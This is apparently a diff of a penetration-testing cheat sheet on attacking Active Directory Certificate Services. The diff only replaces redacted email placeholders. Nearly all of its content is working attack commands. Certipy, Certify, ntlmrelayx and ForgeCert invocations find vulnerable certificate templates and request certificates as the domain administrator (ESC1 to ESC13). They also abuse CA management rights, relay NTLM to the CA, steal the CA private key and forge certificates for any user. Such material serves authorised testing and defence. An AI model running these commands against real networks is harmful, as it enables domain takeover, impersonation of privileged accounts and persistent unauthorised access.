@@ -52,8 +52,8 @@ Certificate Authority (CA)
 
 ```bash
 # Certipy (recommended — comprehensive)
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP -stdout
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP -vulnerable -stdout
+certipy find -u user@domain.com -p password -dc-ip DC_IP -stdout
+certipy find -u user@domain.com -p password -dc-ip DC_IP -vulnerable -stdout
 
 # Certify (from Windows)
 Certify.exe find
@@ -61,7 +61,7 @@ Certify.exe find /vulnerable
 Certify.exe cas                    # Enumerate CAs
 
 # Manual LDAP query for templates
-ldapsearch -H ldap://DC_IP -D "<EMAIL-REDACTED>" -w password \
+ldapsearch -H ldap://DC_IP -D "user@domain.com" -w password \
   -b "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=domain,DC=com" \
   "(objectClass=pKICertificateTemplate)" cn msPKI-Certificate-Name-Flag pKIExtendedKeyUsage
 ```
@@ -74,8 +74,8 @@ ldapsearch -H ldap://DC_IP -D "<EMAIL-REDACTED>" -w password \
 
 ```bash
 # Certipy
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
-  -template VulnTemplate -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template VulnTemplate -upn administrator@domain.com
 
 # Certify (Windows)
 Certify.exe request /ca:CA-NAME /template:VulnTemplate /altname:administrator
@@ -93,8 +93,8 @@ certipy auth -pfx administrator.pfx -dc-ip DC_IP
 
 ```bash
 # Same as ESC1 exploitation
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
-  -template AnyPurposeTemplate -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template AnyPurposeTemplate -upn administrator@domain.com
 ```
 
 ---
@@ -105,11 +105,11 @@ certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
 
 ```bash
 # Step 1: Request enrollment agent cert
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
   -template EnrollmentAgent
 
 # Step 2: Use enrollment agent cert to request on behalf of admin
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
   -template UserTemplate -on-behalf-of 'DOMAIN\administrator' -pfx enrollmentagent.pfx
 
 # Authenticate
@@ -125,15 +125,15 @@ certipy auth -pfx administrator.pfx -dc-ip DC_IP
 ```bash
 # Modify template to become ESC1 vulnerable
 # Using Certipy:
-certipy template -u <EMAIL-REDACTED> -p password -template VulnTemplate \
+certipy template -u user@domain.com -p password -template VulnTemplate \
   -save-old -dc-ip DC_IP
 
 # Template is now ESC1 → exploit as ESC1
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
-  -template VulnTemplate -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template VulnTemplate -upn administrator@domain.com
 
 # Restore original template (cleanup)
-certipy template -u <EMAIL-REDACTED> -p password -template VulnTemplate \
+certipy template -u user@domain.com -p password -template VulnTemplate \
   -configuration old_config.json -dc-ip DC_IP
 ```
 
@@ -148,8 +148,8 @@ certipy template -u <EMAIL-REDACTED> -p password -template VulnTemplate \
 certutil -config "CA_HOST\CA-NAME" -getreg policy\EditFlags
 
 # Exploit: request any template with SAN
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
-  -template User -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template User -upn administrator@domain.com
 ```
 
 ---
@@ -160,19 +160,19 @@ certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
 
 ```bash
 # With ManageCA: enable SubCA template (always allows SAN)
-certipy ca -u <EMAIL-REDACTED> -p password -ca CA-NAME -dc-ip DC_IP \
+certipy ca -u user@domain.com -p password -ca CA-NAME -dc-ip DC_IP \
   -enable-template SubCA
 
 # Request SubCA cert with admin SAN (will be denied — "pending")
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
-  -template SubCA -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template SubCA -upn administrator@domain.com
 
 # With ManageCertificates: approve the pending request
-certipy ca -u <EMAIL-REDACTED> -p password -ca CA-NAME -dc-ip DC_IP \
+certipy ca -u user@domain.com -p password -ca CA-NAME -dc-ip DC_IP \
   -issue-request REQUEST_ID
 
 # Retrieve the issued certificate
-certipy req -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
   -retrieve REQUEST_ID
 ```
 
@@ -205,7 +205,7 @@ Weak certificate mapping allows impersonation when `CT_FLAG_NO_SECURITY_EXTENSIO
 
 ```bash
 # Change victim's UPN to admin, request cert, change back
-certipy shadow auto -u <EMAIL-REDACTED> -p pass -account victim -dc-ip DC_IP
+certipy shadow auto -u attacker@domain.com -p pass -account victim -dc-ip DC_IP
 ```
 
 ### ESC10: Weak Certificate Mapping (Registry-based)
@@ -226,7 +226,7 @@ ntlmrelayx.py -t "rpc://CA_HOST" -rpc-mode ICPR -icpr-ca-name "CA-NAME" \
 Template's issuance policy OID is linked to a group → certificate grants that group membership.
 
 ```bash
-certipy req -u <EMAIL-REDACTED> -p pass -ca CA-NAME -target CA_HOST \
+certipy req -u user@domain.com -p pass -ca CA-NAME -target CA_HOST \
   -template ESC13Template
 # Certificate grants membership in linked group
 ```
@@ -241,10 +241,10 @@ With CA private key → forge any certificate.
 
 ```bash
 # Extract CA private key (requires admin on CA server)
-certipy ca -backup -u <EMAIL-REDACTED> -p password -ca CA-NAME -target CA_HOST
+certipy ca -backup -u admin@domain.com -p password -ca CA-NAME -target CA_HOST
 
 # Forge certificate for any user
-certipy forge -ca-pfx ca.pfx -upn <EMAIL-REDACTED> -subject "CN=Administrator,CN=Users,DC=domain,DC=com"
+certipy forge -ca-pfx ca.pfx -upn administrator@domain.com -subject "CN=Administrator,CN=Users,DC=domain,DC=com"
 
 # Authenticate with forged cert
 certipy auth -pfx forged.pfx -dc-ip DC_IP
@@ -256,7 +256,7 @@ certipy auth -pfx forged.pfx -dc-ip DC_IP
 
 ```cmd
 ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword "pass" --Subject "CN=User" \
-  --SubjectAltName "<EMAIL-REDACTED>" --NewCertPath forged.pfx --NewCertPassword "pass"
+  --SubjectAltName "administrator@domain.com" --NewCertPath forged.pfx --NewCertPassword "pass"
 ```
 
 ---
